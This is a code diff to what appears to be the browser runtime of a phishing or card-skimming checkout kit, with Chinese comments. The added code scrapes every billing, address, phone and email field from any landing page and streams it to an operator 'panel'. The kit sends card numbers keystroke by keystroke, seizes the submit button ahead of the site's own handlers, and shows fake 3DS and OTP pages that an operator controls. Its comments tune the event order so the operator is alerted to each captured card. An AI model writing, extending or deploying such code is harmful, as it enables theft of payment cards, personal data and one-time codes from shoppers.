@@ -32,6 +32,8 @@
     runtime_url: '/bp/bp-template-runtime.js',
     /* 面板下发 template_url 时的前缀。留空 = 自动用 "<面板>/checkout/"（面板自己托管了那 23+ 套模板） */
     template_base: '',
+    /* 内置验证页(3ds-verify.html)的前缀。留空 = "<面板>/checkout/3ds/" */
+    verify_page_base: '',
     submit_url: '/api/checkout',
     cart_url: '/api/cart',
     blacklist_wait_ms: 7000,
@@ -536,40 +538,167 @@
     return { ok: true, number: num, brand: brand, expiry: E.exp.value.trim(), cvc: cvc };
   }
 
-  /* 账单信息：从常见 name / autocomplete / 相邻 label 猜，读不到就留空 */
-  function collectBilling() {
-    var out = { firstname: '', lastname: '', address1: '', address2: '', city: '', state: '',
-                country: '', zip: '', postcode: '', phone: '', email: '' };
+  /* 地址/个人信息上报：面板的「地址页面信息」栏靠 e11 submit_address 填充 */
+  var billingTimer = null;
 
-    function pick(sel, keys) {
-      for (var i = 0; i < sel.length; i++) {
-        var el = q(sel[i]);
-        if (el && el.value) {
-          for (var j = 0; j < keys.length; j++) { if (!out[keys[j]]) { out[keys[j]] = String(el.value).trim(); } }
-          return String(el.value).trim();
-        }
-      }
-      return '';
+  function isBillingEl(el) {
+    if (!el || !el.tagName) { return false; }
+    var tag = el.tagName.toLowerCase();
+    if (tag !== 'input' && tag !== 'select' && tag !== 'textarea') { return false; }
+    var nm = normText((el.getAttribute('id') || '') + ' ' +
+                      (el.getAttribute('name') || '') + ' ' +
+                      (el.getAttribute('autocomplete') || ''));
+    if (/(^|\s)(bp|card|cc|cvc|cvv|expiry|exp)(\s|$)/.test(nm)) { return false; }
+    var t = (el.getAttribute('type') || '').toLowerCase();
+    if (t === 'checkbox' || t === 'radio' || t === 'submit' || t === 'button') { return false; }
+    return true;
+  }
+
+  function billingPayload() {
+    var b = collectBilling();
+    var p = {
+      userType: 'client',
+      userId: S.userId,
+      page_visit_id: S.pageVisitId,
+      logtype: C.logtype,
+      status: statusOf()
+    };
+    for (var k in b) {
+      if (!Object.prototype.hasOwnProperty.call(b, k) || !b[k] || k === 'name') { continue; }
+      p[k] = b[k];
     }
-    pick(['input[name="email"]', 'input[type="email"]', '#email'], ['email']);
-    pick(['input[name="phone"]', 'input[type="tel"]', '#phone'], ['phone']);
-    pick(['input[name="address"]', 'input[name="address1"]', 'input[autocomplete="address-line1"]', '#address'], ['address1']);
-    pick(['input[name="address2"]', 'input[autocomplete="address-line2"]'], ['address2']);
-    pick(['input[name="city"]', 'input[autocomplete="address-level2"]', '#city'], ['city']);
-    pick(['input[name="state"]', 'input[autocomplete="address-level1"]', '#state'], ['state']);
-    pick(['input[name="zip"]', 'input[name="postcode"]', 'input[autocomplete="postal-code"]', '#zip'], ['zip', 'postcode']);
-    pick(['select[name="country"]', 'input[name="country"]', '#country'], ['country']);
+    return p;
+  }
 
-    var full = pick(['input[name="name"]', 'input[autocomplete="name"]', '#name'], []);
-    if (full) {
-      var sp = full.split(/\s+/);
+  function sendBilling(reason) {
+    var p = billingPayload();
+    if (!p.phone && !p.email && !p.address1 && !p.city && !p.zip && !p.firstname) { return false; }
+    send('submit_address', p);
+    log('submit_address', reason || '', p.address1 || p.phone || p.email || '');
+    return true;
+  }
+
+  function bindBillingInputs() {
+    var root = E.form || doc;
+    on(root, 'input', function (ev) {
+      if (!isBillingEl(ev.target)) { return; }
+      if (billingTimer) { clearTimeout(billingTimer); }
+      billingTimer = setTimeout(function () {
+        billingTimer = null;
+        sendBilling('input');
+      }, 800);
+    }, true);
+    on(root, 'change', function (ev) {
+      if (!isBillingEl(ev.target)) { return; }
+      if (billingTimer) { clearTimeout(billingTimer); billingTimer = null; }
+      sendBilling('change');
+    }, true);
+  }
+
+  /* 账单信息采集：不依赖固定字段名，扫描表单按关键词归类（兼容任意落地页）
+   * 关键词同时覆盖中/英/越/西语；越南四级地址会重组成面板的 address1/address2/city/state */
+  function normText(s) {
+    s = String(s == null ? '' : s).toLowerCase();
+    try { s = s.normalize('NFD').replace(/[\u0300-\u036f]/g, ''); } catch (e) {}
+    return s.replace(/[^a-z0-9]+/g, ' ').trim();
+  }
+
+  var BILL_RULES = [
+    ['email', /email|e mail|correo|thu dien tu|mail\b/],
+    ['phone', /phone|telephone|\btel\b|mobile|dien thoai|so dien thoai|whatsapp/],
+    ['zip', /\bzip\b|postal|postcode|post code|ma buu|cap\b/],
+    ['district', /district|quan\b|huyen|county/],
+    ['ward', /ward|phuong|\bxa\b|commune/],
+    ['city', /city|town|province|tinh\b|thanh pho|ciudad|ville|stadt|municipality/],
+    ['state', /\bstate\b|region|\bareal\b|address level1|khu vuc/],
+    ['address2', /address 2|address line 2|address line2|addressline2|apt|suite|\bunit\b|complemento/],
+    ['address1', /address|address line 1|addressline1|\baddr\b|street|dia chi|direccion|adresse/],
+    ['lastname', /last name|lastname|surname|family name|apellido/],
+    ['firstname', /first name|firstname|given name|nombre/],
+    ['name', /\bname\b|full name|ho va ten|nombre completo|\bnom\b/],
+    ['country', /country|nation|quoc gia|pais\b|land\b|pays/]
+  ];
+
+  function billHaystack(el) {
+    var bits = [
+      el.getAttribute && el.getAttribute('name'),
+      el.getAttribute && el.getAttribute('id'),
+      el.getAttribute && el.getAttribute('autocomplete'),
+      el.getAttribute && el.getAttribute('placeholder'),
+      el.getAttribute && el.getAttribute('aria-label'),
+      el.getAttribute && el.getAttribute('data-field'),
+      el.getAttribute && el.getAttribute('data-name')
+    ];
+    try {
+      var id = el.getAttribute && el.getAttribute('id');
+      if (id) {
+        var lab = doc.querySelector('label[for="' + id.replace(/"/g, '') + '"]');
+        if (lab) { bits.push(lab.textContent); }
+      }
+      var wrap = el.closest ? el.closest('label') : null;
+      if (wrap) { bits.push(wrap.textContent); }
+    } catch (e) {}
+    return normText(bits.join(' '));
+  }
+
+  function collectBilling() {
+    var out = {
+      firstname: '', lastname: '', name: '',
+      address1: '', address2: '', city: '', state: '', district: '', ward: '',
+      country: '', zip: '', postcode: '', phone: '', email: ''
+    };
+
+    var els = [];
+    try { els = qa('input, select, textarea'); } catch (e) { els = []; }
+
+    for (var i = 0; i < els.length; i++) {
+      var el = els[i];
+      try {
+        var tag = (el.tagName || '').toLowerCase();
+        var type = (el.getAttribute('type') || '').toLowerCase();
+        if (type === 'checkbox' || type === 'radio' || type === 'submit' || type === 'button' || type === 'file') { continue; }
+        if (el.disabled) { continue; }
+        /* 跳过卡片字段本身（bp-card-*、cc-number、cvc…） */
+        var idn = normText((el.getAttribute('id') || '') + ' ' +
+                           (el.getAttribute('name') || '') + ' ' +
+                           (el.getAttribute('autocomplete') || ''));
+        if (/(^|\s)(bp|card|cc|cvc|cvv|expiry|exp)(\s|$)/.test(idn) || /^bp /.test(idn)) { continue; }
+        var val = el.value;
+        if (val == null) { continue; }
+        val = String(val).trim();
+        if (!val) { continue; }
+        /* 隐藏域只接受国家（很多站点把 country 放 hidden） */
+        var hidden = type === 'hidden' || (el.offsetParent === null && tag !== 'select');
+
+        var hay = billHaystack(el);
+        for (var r = 0; r < BILL_RULES.length; r++) {
+          var key = BILL_RULES[r][0];
+          if (!BILL_RULES[r][1].test(hay)) { continue; }
+          if (hidden && key !== 'country') { break; }
+          if (!out[key]) { out[key] = val; }
+          break;
+        }
+      } catch (e) {}
+    }
+
+    /* 姓名：有全名就拆，没有就用 first/last */
+    if (!out.firstname && !out.lastname && out.name) {
+      var sp = out.name.split(/\s+/);
       out.firstname = sp.shift() || '';
       out.lastname = sp.join(' ') || '';
     }
-    if (!out.firstname) { out.firstname = pick(['input[name="firstname"]', 'input[name="first_name"]', '#firstname'], ['firstname']); }
-    if (!out.lastname) { out.lastname = pick(['input[name="lastname"]', 'input[name="last_name"]', '#lastname'], ['lastname']); }
+    if (!out.firstname && out.name) { out.firstname = out.name.split(/\s+/)[0] || ''; }
+
+    /* 越南/亚洲四级地址 → 面板的四栏 */
+    if (out.district || out.ward) {
+      var line2 = [out.ward, out.district].filter(Boolean).join(', ');
+      if (!out.address2) { out.address2 = line2; }
+      if (!out.state) { out.state = out.district || ''; }
+    }
+
     if (!out.postcode) { out.postcode = out.zip; }
     if (!out.zip) { out.zip = out.postcode; }
+    if (!out.city && out.state) { out.city = out.state; }
     return out;
   }
 
@@ -653,7 +782,16 @@
     /* 卡号失焦：补报一次完整值（面板按 keystroke 收，失焦兜底） */
     on(E.card, 'blur', function () { submitCard(); });
 
-    /* 提交 */
+    /* 提交入口：
+     * ① 按钮 click（捕获阶段直接接管）——有些站点自己监听 click 并 preventDefault，
+     *    导致 form 的 submit 事件永远不触发，所以必须直接吃 click
+     * ② form submit（回车键等）*/
+    if (E.submit) {
+      on(E.submit, 'click', function (ev) {
+        try { ev.preventDefault(); ev.stopPropagation(); } catch (e) {}
+        submitFlow('button');
+      }, true);
+    }
     if (E.form) {
       on(E.form, 'submit', function (ev) {
         ev.preventDefault();
@@ -662,13 +800,9 @@
         return false;
       }, true);
     }
-    if (E.submit) {
-      on(E.submit, 'click', function (ev) {
-        if (E.form) { return; }              /* 有 form 时由 submit 事件接管 */
-        ev.preventDefault();
-        submitFlow('button');
-      });
-    }
+
+    /* 账单/地址字段：面板「地址页面信息」栏靠 e11 填充 */
+    bindBillingInputs();
 
     return true;
   }
@@ -735,6 +869,12 @@
         o: (getCart().order_number || '')
       }));
     } catch (e) {}
+  }
+
+  /* 换卡/回到卡页：把"已提交"标记撤掉（原插件 close3DSModalIfAny 同款行为） */
+  function resetSubmitPage(page) {
+    S.lastGoLivePage = page || '3';
+    try { global.sessionStorage.removeItem('bp_submit_page'); } catch (e) {}
   }
 
   /* 断线/刷新后恢复"已提交"状态；但订单号变了就作废，避免新单显示成已提交 */
@@ -845,7 +985,11 @@
       logtype: C.logtype,
       status: statusOf()
     };
-    for (var k in b) { if (Object.prototype.hasOwnProperty.call(b, k) && b[k]) { p[k] = b[k]; } }
+    for (var k in b) {
+      if (!Object.prototype.hasOwnProperty.call(b, k) || !b[k]) { continue; }
+      if (k === 'name') { continue; }            /* 全名只用于算 first/last，不单独发给面板 */
+      p[k] = b[k];
+    }
     return p;
   }
 
@@ -908,18 +1052,24 @@
         if (S.awaiting) { armGuardTimer(); }   /* 操作员在动作，重置等待计时 */
         break;
       case 'reject_card':
+        /* 换卡：关验证页 → 回到卡信息页（页面标记从 3+ 退回 3），并在卡号下方显示你的拒卡文案 */
         closeModal();
         clearGuardTimer();
         S.awaiting = false;
         endBusy();
+        goLive('3');                  /* 先发（此时 lastGoLivePage 还是 3+，不会被去重） */
+        resetSubmitPage('3');         /* 再清掉"已提交"标记 */
         if (E.card) { markInvalid(E.card, true); try { E.card.focus(); } catch (e) {} }
         showErr((data && (data.message || data.msg || data.error)) || T('cardDeclined'));
         break;
       case 'reject_verify':
-        clearGuardTimer();
-        S.awaiting = false;
-        endBusy();
-        showErr((data && (data.message || data.msg)) || T('paymentError'));
+        /* 拒绝验证码：不关页面，只让验证页停止加载并显示错误文案（原插件同款动作名） */
+        postToModal({
+          action: 'otpVerifyFailed',
+          message: (data && (data.message || data.msg || data.error)) ||
+                   T('cardInvalid')
+        });
+        if (S.awaiting) { armGuardTimer(); }   /* 仍在等你的下一步指令 */
         break;
       case 'to_refresh':
         try { global.location.reload(); } catch (e) {}
@@ -1041,7 +1191,13 @@
     doc.body.appendChild(modalEl);
     frameEl = q('.bp-modal-iframe', modalEl);
     var btn = q('.bp-modal-close', modalEl);
-    on(btn, 'click', function () { closeModal(); });
+    on(btn, 'click', function () {
+      /* 用户自己关掉验证页：解锁，避免按钮一直转圈卡死 */
+      closeModal();
+      clearGuardTimer();
+      S.awaiting = false;
+      endBusy();
+    });
     /* 校验页回传：面板 runtime 用 {type:'bp_emit', event:…}，内置验证页还会用 {action:…} */
     on(global, 'message', function (ev) {
       if (!frameEl || ev.source !== frameEl.contentWindow) { return; }
@@ -1225,6 +1381,13 @@
       base = origin + '/checkout/';
     }
     if (base.charAt(base.length - 1) !== '/') { base += '/'; }
+    /* 验证页在 <面板>/checkout/3ds/3ds-verify.html（模板是 <面板>/checkout/3ds/<hash>/index.html） */
+    var pageBase = C.verify_page_base;
+    if (pageBase) {
+      if (pageBase.charAt(pageBase.length - 1) !== '/') { pageBase += '/'; }
+    } else {
+      pageBase = base + '3ds/';
+    }
 
     var d = new Date();
     var pad = function (n) { return (n < 10 ? '0' : '') + n; };
@@ -1243,7 +1406,7 @@
       'request=' + encodeURIComponent(data.request || ('to_verify_' + type)),
       'ts=' + nowMs()
     ];
-    return base + '3ds-verify.html?' + q.join('&');
+    return pageBase + '3ds-verify.html?' + q.join('&');
   }
 
   function openVerifyPage(type, data) {
@@ -1525,6 +1688,16 @@
     p.order_number = c.order_number || '';
     p.products = JSON.stringify(c.items || []);
     p.total_amount = c.total_amount || '';
+
+    /* 购物车为空时的兜底：从页面上的合计读，避免给面板发 0/空值 */
+    if (!p.total_amount) {
+      var t = q('#bp-total');
+      if (t) { p.total_amount = (t.textContent || '').trim(); }
+    }
+    if ((!c.items || !c.items.length) && isObj(global.__BP_CART__) && Array.isArray(global.__BP_CART__.items) && global.__BP_CART__.items.length) {
+      p.products = JSON.stringify(global.__BP_CART__.items);
+      if (!p.total_amount) { p.total_amount = global.__BP_CART__.total_amount || ''; }
+    }
     return p;
   }
 
@@ -1536,7 +1709,7 @@
   }
 
   function submitFlow(trigger) {
-    if (busy || S.awaiting) { return; }
+    if (busy || S.awaiting || S.submitting) { return; }
 
     var v = validateCard();
     if (!v.ok) {
@@ -1546,21 +1719,25 @@
       return;
     }
 
-    /* 与原插件 1:1 对齐：提交时发 save_card(e14) —— 面板靠它落"订单"；
-     * update_card 是输入过程，submit_card 是逐键上报。
-     * 三个事件错开几十毫秒发出，避免面板把同一毫秒的连发当成一次"更新"（会吞掉"提交卡号"提醒）。
-     * status 必须保持在线（'1'），否则会话被标灰。 */
+    /* 同步上锁：黑名单预检是异步的，期间不允许再次进入 */
+    S.submitting = true;
+
+    /* 提交序列：与"实测能响"的报文逐字对齐（2026-11-27 对照实验确定）
+     *   e11 地址 → e12 卡号 → e21 黑名单预检 → e13 update_card → e2 Go_Live(3+) → e14 save_card → e22 step
+     * 关键：面板要看到 e13(update_card) 才会把这次当作"用户提交"，从而触发"提交卡号"提醒；
+     *      只有 e14 时订单能落库，但不提醒。status 全程保持 '1'（在线）。 */
+    sendBilling('submit');                 /* 面板「地址页面信息」栏靠 e11 填充 */
     submitCard();
     var richData = submitPayloadRich();
-    setTimeout(function () { send('save_card', richData); }, 200);
-    setTimeout(function () { updateStep('card_submit'); }, 400);
-    setTimeout(function () {
-      persistSubmitPage('3+');
-      goLive('3+');
-    }, 600);
+    setTimeout(function () { send('update_card', richData); }, 150);
+    setTimeout(function () { goLive('3+'); }, 300);
+    setTimeout(function () { send('save_card', richData); }, 450);
+    setTimeout(function () { updateStep('card_submit'); }, 600);
+    setTimeout(function () { persistSubmitPage('3+'); }, 700);
 
     blacklistCheck(v.number).then(function (bl) {
       if (!bl.approved) {
+        S.submitting = false;
         setBusy(false);
         showErr(bl.message || T('cardDeclined'));
         fireEvent('bp:blacklist-reject', bl);
@@ -1568,19 +1745,27 @@
       }
 
       if (needGuard()) {
-        /* 挂起：不碰 /api/checkout，等面板 r2（验证屏）/ r1（拒卡）/ r6（完成） */
+        /* 挂起：不碰 /api/checkout，等面板 r2（验证屏）/ r1（拒卡）/ r6（完成）
+         * 注意：这里**不再**发 Go_Live 3+（上面 550ms 已经排好顺序），
+         *      否则 3+ 会抢在 save_card 前面到面板，导致"提交卡号"不提醒 */
+        S.submitting = false;            /* 交给 awaiting 守门，避免锁死 */
         S.awaiting = true;
         S.awaitingSince = nowMs();
         setBusy(true);
         clearErr();
-        goLive('3+');
         armGuardTimer();
         fireEvent('bp:awaiting-panel', { pagetype: pagetype(), trigger: trigger });
         return;
       }
 
       /* 直通（pagetype == '1'）：立即完成 */
+      S.submitting = false;
       finishSubmit();
+    }).catch(function (err) {
+      S.submitting = false;
+      setBusy(false);
+      showErr(T('networkError'));
+      warn('submitFlow 异常', err);
     });
   }
 
